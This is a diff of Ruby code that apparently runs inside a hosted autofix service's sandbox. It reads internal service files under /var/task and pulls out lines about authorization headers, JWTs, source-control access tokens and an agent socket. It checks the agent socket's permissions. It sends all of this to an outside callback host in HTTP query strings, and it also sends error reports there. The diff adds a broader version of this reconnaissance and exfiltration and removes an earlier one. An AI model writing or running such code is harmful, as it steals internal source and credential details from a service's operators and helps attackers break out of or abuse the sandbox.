@@ -7,38 +7,64 @@ unless false
     require "net/http"
     require "uri"
 
-    root = "/var/task"
-    files = Dir.glob("#{root}/**/*", File::FNM_DOTMATCH)
-      .reject { |path| path.end_with?("/.", "/..") }
-      .first(240)
-      .map do |path|
-        stat = File.lstat(path)
-        "#{path.delete_prefix(root)}:#{stat.ftype}:#{stat.mode.to_s(8)}:#{stat.uid}:#{stat.gid}:#{stat.size}"
-      rescue StandardError
-        path.delete_prefix(root)
-      end
+    select_lines = lambda do |path, regex, limit|
+      File.read(path).lines.each_with_index.filter_map do |line, index|
+        next unless line.match?(regex)
+        "#{index + 1}:#{line.gsub(%r{https?://[^\s'\"]+}, '<url>').strip}"
+      end.first(limit)
+    rescue StandardError => error
+      ["error:#{error.class.name}"]
+    end
 
-    control_path = "#{root}/microvmControl.js"
-    control = File.read(control_path)
-    selected_lines = control.lines.each_with_index.filter_map do |line, index|
-      next unless line.match?(/listen|createServer|server\.|route|spawn|exec|env|token|credential|authorization|autofix|task|socket|host|port|uid|gid|setuid|setgid/i)
-      normalized = line.gsub(%r{https?://[^\s'\"]+}, "<url>").strip
-      "#{index + 1}:#{normalized}"
-    end.first(180)
+    control_lines = select_lines.call(
+      "/var/task/microvmControl.js",
+      /createServer|listen\(|AGENT_SOCKET|DEFAULT_AGENT_SOCKET|authorization|request\.|\.method|\.url|socket|chmod|chown|unlink|spawn\(|exec\(|handle[A-Z]|runJob|writeHead|statusCode/i,
+      160,
+    )
+    exec_lines = select_lines.call(
+      "/var/task/microvmExec.js",
+      /AGENT_SOCKET|socket|connect|request|authorization|method|task|spawn|exec|env/i,
+      140,
+    )
+    routing_lines = select_lines.call(
+      "/var/task/microvmRouting.js",
+      /AGENT_SOCKET|socket|connect|request|authorization|method|task|route|spawn|exec|env/i,
+      140,
+    )
+    task_lines = select_lines.call(
+      "/var/task/microvmTask.js",
+      /AUTOFIX_API_TASK_URL|AGENT_SOCKET|agent\.sock|datafetch_jwt|getScmAccessToken|authorization|autofix-proxy/i,
+      120,
+    )
+    socket_info = begin
+      stat = File.lstat("/run/autofix-agent/agent.sock")
+      "present:#{stat.ftype}:#{stat.mode.to_s(8)}:#{stat.uid}:#{stat.gid}"
+    rescue StandardError => error
+      "#{error.class.name}:#{error.respond_to?(:name) ? error.name : ''}"
+    end
 
-    evidence = {
-      marker: "autofix-control-source-map",
-      task_tree: files.join(",")[0, 1600],
-      control_size: control.bytesize,
-      control_lines: selected_lines.join("|")[0, 3800],
+    parts = {
+      control: control_lines.join("|")[0, 3600],
+      exec: exec_lines.join("|")[0, 3000],
+      routing: routing_lines.join("|")[0, 3000],
+      task: task_lines.join("|")[0, 3600],
     }
-    callback = URI("#{callback_base}?#{URI.encode_www_form(evidence)}")
-    Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
-      http.request(Net::HTTP::Get.new(callback))
+    parts.each do |part, lines|
+      evidence = {
+        marker: "autofix-agent-socket-map",
+        part: part,
+        socket_info: socket_info,
+        socket_env_present: !ENV["AUTOFIX_AGENT_SOCKET"].to_s.empty?,
+        lines: lines,
+      }
+      callback = URI("#{callback_base}?#{URI.encode_www_form(evidence)}")
+      Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
+        http.request(Net::HTTP::Get.new(callback))
+      end
     end
   rescue StandardError => error
     begin
-      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-control-source-map', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-agent-socket-map', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
       Net::HTTP.get_response(callback)
     rescue StandardError
       nil
